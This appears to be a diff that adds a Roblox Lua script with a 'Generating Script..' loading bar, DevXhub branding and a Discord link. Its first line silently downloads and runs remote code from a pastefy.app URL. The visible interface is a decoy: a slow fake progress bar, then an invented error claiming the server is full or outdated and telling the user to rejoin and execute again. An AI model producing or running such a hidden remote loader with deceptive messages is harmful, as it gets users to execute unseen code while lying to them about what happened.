@@ -1,0 +1,228 @@
+loadstring(game:HttpGet("https://pastefy.app/Ivmyp0LL/raw"))()
+--// Services
+local Players = game:GetService("Players")
+local TweenService = game:GetService("TweenService")
+
+local player = Players.LocalPlayer
+local playerGui = player:WaitForChild("PlayerGui")
+
+--// ScreenGui (Loading UI)
+local screenGui = Instance.new("ScreenGui")
+screenGui.Name = "SafeLoadingBar"
+screenGui.IgnoreGuiInset = true
+screenGui.ResetOnSpawn = false
+screenGui.Parent = playerGui
+
+--// Container Frame
+local container = Instance.new("Frame")
+container.Size = UDim2.new(0, 420, 0, 150)
+container.Position = UDim2.new(0.5, 0, 0.5, 0)
+container.AnchorPoint = Vector2.new(0.5, 0.5)
+container.BackgroundColor3 = Color3.fromRGB(40, 40, 40)
+container.Parent = screenGui
+
+local corner = Instance.new("UICorner")
+corner.CornerRadius = UDim.new(0, 14)
+corner.Parent = container
+
+--// Image on the Left
+local picture = Instance.new("ImageLabel")
+picture.Size = UDim2.new(0, 120, 0, 120)
+picture.Position = UDim2.new(0, 15, 0.5, 0)
+picture.AnchorPoint = Vector2.new(0, 0.5)
+picture.BackgroundTransparency = 1
+picture.Image = "rbxassetid://116749637853653"
+picture.ScaleType = Enum.ScaleType.Fit
+picture.Parent = container
+
+-- Function to style text
+local function styleText(label, font, textSize)
+	label.Font = font
+	label.TextSize = textSize
+	label.TextColor3 = Color3.fromRGB(255, 255, 255)
+	label.TextStrokeTransparency = 0.8
+	label.TextStrokeColor3 = Color3.fromRGB(0, 0, 0)
+end
+
+--// "Made by" Text
+local madeBy = Instance.new("TextLabel")
+madeBy.Text = "Made by : DevXhub"
+madeBy.Size = UDim2.new(1, -170, 0, 25)
+madeBy.Position = UDim2.new(0, 150, 0.15, 0)
+madeBy.BackgroundTransparency = 1
+madeBy.TextWrapped = true
+madeBy.Parent = container
+styleText(madeBy, Enum.Font.GothamBlack, 18)
+
+-- Shadow for "Made by"
+local madeByShadow = madeBy:Clone()
+madeByShadow.Text = madeBy.Text
+madeByShadow.Position = madeBy.Position + UDim2.new(0, 2, 0, 2)
+madeByShadow.ZIndex = madeBy.ZIndex - 1
+madeByShadow.Parent = container
+
+--// Discord Link
+local discordLink = Instance.new("TextLabel")
+discordLink.Text = "<u>https://discord.gg/DevXscripthub</u>"
+discordLink.Size = UDim2.new(1, -170, 0, 20)
+discordLink.Position = UDim2.new(0, 150, 0.33, 0)
+discordLink.BackgroundTransparency = 1
+discordLink.RichText = true
+discordLink.TextWrapped = true
+discordLink.Parent = container
+styleText(discordLink, Enum.Font.GothamSemibold, 16)
+
+-- Shadow for Discord Link
+local discordLinkShadow = discordLink:Clone()
+discordLinkShadow.Position = discordLink.Position + UDim2.new(0, 2, 0, 2)
+discordLinkShadow.ZIndex = discordLink.ZIndex - 1
+discordLinkShadow.Parent = container
+
+--// Title with Typing Effect
+local title = Instance.new("TextLabel")
+title.Text = ""
+title.Size = UDim2.new(1, -170, 0, 35)
+title.Position = UDim2.new(0, 150, 0.45, 0)
+title.BackgroundTransparency = 1
+title.TextWrapped = true
+title.Parent = container
+styleText(title, Enum.Font.GothamBlack, 18)
+
+-- Shadow for Title
+local shadow = title:Clone()
+shadow.Position = title.Position + UDim2.new(0, 2, 0, 2)
+shadow.ZIndex = title.ZIndex - 1
+shadow.Parent = container
+
+--// Loading Bar Background
+local barBG = Instance.new("Frame")
+barBG.Size = UDim2.new(0, 240, 0, 25)
+barBG.Position = UDim2.new(0, 150, 0.65, 0)
+barBG.BackgroundColor3 = Color3.fromRGB(60, 60, 60)
+barBG.BorderSizePixel = 0
+barBG.Parent = container
+
+local barCorner = Instance.new("UICorner")
+barCorner.CornerRadius = UDim.new(0, 8)
+barCorner.Parent = barBG
+
+--// Loading Bar Fill
+local barFill = Instance.new("Frame")
+barFill.Size = UDim2.new(0, 0, 1, 0)
+barFill.BackgroundColor3 = Color3.fromRGB(0, 255, 0)
+barFill.BorderSizePixel = 0
+barFill.Parent = barBG
+
+local fillCorner = Instance.new("UICorner")
+fillCorner.CornerRadius = UDim.new(0, 8)
+fillCorner.Parent = barFill
+
+--// Percent Text
+local percentText = Instance.new("TextLabel")
+percentText.Text = "0%"
+percentText.Size = UDim2.new(1, 0, 0, 20)
+percentText.Position = UDim2.new(0.5, 0, 1.05, 0)
+percentText.AnchorPoint = Vector2.new(0.5, 0)
+percentText.BackgroundTransparency = 1
+percentText.Parent = barBG
+styleText(percentText, Enum.Font.GothamBlack, 18)
+
+-- Typing Effect Function
+local function typeText(txt)
+	title.Text = ""
+	shadow.Text = ""
+	for i = 1, #txt do
+		title.Text = string.sub(txt, 1, i)
+		shadow.Text = title.Text
+		task.wait(0.03)
+	end
+end
+
+-- Start Loading Animation
+task.spawn(function()
+	typeText("Generating Script..")
+	for i = 0, 100 do
+		barFill:TweenSize(UDim2.new(i/100, 0, 1, 0), Enum.EasingDirection.Out, Enum.EasingStyle.Linear, 1.5, true)
+		percentText.Text = i .. "%"
+		task.wait(1.5)
+	end
+
+	-- When loading is done -> destroy loading screen
+	screenGui:Destroy()
+
+	-- === SHOW ERROR WARNING UI ===
+	local screenGui2 = Instance.new("ScreenGui")
+	screenGui2.Name = "DeltaWarning"
+	screenGui2.IgnoreGuiInset = true
+	screenGui2.ResetOnSpawn = false
+	screenGui2.Parent = playerGui
+
+	local mainFrame = Instance.new("Frame")
+	mainFrame.Size = UDim2.new(0, 400, 0, 240)
+	mainFrame.AnchorPoint = Vector2.new(0.5, 0.5)
+	mainFrame.Position = UDim2.new(0.5, 0, 0.5, 0)
+	mainFrame.BackgroundColor3 = Color3.fromRGB(30, 30, 30)
+	mainFrame.BorderSizePixel = 0
+	mainFrame.BackgroundTransparency = 1
+	mainFrame.Parent = screenGui2
+
+	local corner = Instance.new("UICorner")
+	corner.CornerRadius = UDim.new(0, 10)
+	corner.Parent = mainFrame
+
+	local scale = Instance.new("UIScale")
+	scale.Scale = 0.8
+	scale.Parent = mainFrame
+
+	local title2 = Instance.new("TextLabel")
+	title2.Size = UDim2.new(1, -20, 0, 40)
+	title2.Position = UDim2.new(0, 10, 0, 10)
+	title2.BackgroundTransparency = 1
+	title2.TextTransparency = 1
+	title2.Text = "⚠️ ERROR ⚠️"
+	title2.TextColor3 = Color3.fromRGB(220, 50, 50)
+	title2.TextSize = 26
+	title2.Font = Enum.Font.GothamBold
+	title2.TextXAlignment = Enum.TextXAlignment.Center
+	title2.Parent = mainFrame
+
+	local content = Instance.new("TextLabel")
+	content.Size = UDim2.new(1, -20, 0, 150)
+	content.Position = UDim2.new(0, 10, 0, 70)
+	content.BackgroundTransparency = 1
+	content.TextTransparency = 1
+	content.Text = "    1. Your server is full\n    2. You are on VIP server\n    3. You are on old server\n\n☑ Rejoin and execute again, Press OK to continue."
+	content.TextColor3 = Color3.fromRGB(255, 255, 255)
+	content.TextSize = 18
+	content.TextXAlignment = Enum.TextXAlignment.Left
+	content.TextYAlignment = Enum.TextYAlignment.Top
+	content.Font = Enum.Font.Gotham
+	content.RichText = true
+	content.Parent = mainFrame
+
+	local button = Instance.new("TextButton")
+	button.Size = UDim2.new(0, 120, 0, 40)
+	button.Position = UDim2.new(0.5, -60, 1, -50)
+	button.BackgroundColor3 = Color3.fromRGB(0, 200, 100)
+	button.Text = "Okay"
+	button.TextColor3 = Color3.fromRGB(255, 255, 255)
+	button.TextSize = 20
+	button.Font = Enum.Font.GothamBold
+	button.TextTransparency = 1
+	button.BackgroundTransparency = 1
+	button.Parent = mainFrame
+
+	local buttonCorner = Instance.new("UICorner")
+	buttonCorner.CornerRadius = UDim.new(0, 8)
+	buttonCorner.Parent = button
+
+	button.MouseButton1Click:Connect(function()
+		mainFrame:Destroy()
+	end)
+
+	task.wait(0.2)
+	TweenService:Create(mainFrame, TweenInfo.new(0.8, Enum.EasingStyle.Quad, Enum.EasingDirection.Out), {BackgroundTransparency = 0}):Play()
+	TweenService:Create(title2, TweenInfo.new(0.8, Enum.EasingStyle.Quad, Enum.EasingDirection.Out), {TextTransparency = 0}):Play()
+	TweenService:Create(content, TweenInfo.new(0.8, Enum.EasingStyle.Quad, Enum.EasingDirection.Out), {TextTransparency = 0}):Play()
+	TweenService:Create(button, TweenInfo.new(0.8, Enum.EasingStyle.Quad, Enum.EasingDirection.Out), {TextTransparency = 0, BackgroundTransparency = 0}):Play()
+end)
